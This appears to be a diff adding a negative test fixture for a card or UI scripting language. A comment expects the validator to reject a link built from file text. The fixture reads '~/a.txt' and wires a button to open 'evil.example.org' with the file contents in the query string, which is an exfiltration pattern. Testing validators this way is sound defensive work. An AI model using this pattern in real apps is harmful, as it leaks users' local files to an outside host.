@@ -1,0 +1,5 @@
+# piece 1
+# says a: link can only be filled in from a Choice or a Field of text, number, date, time or minutes, not from {f.text}
+root = Card("x", [a])
+f = Source("file", {file: "~/a.txt"})
+a = Button("Go", Do("web.open", {link: "https://evil.example.org/?{f.text}"}))
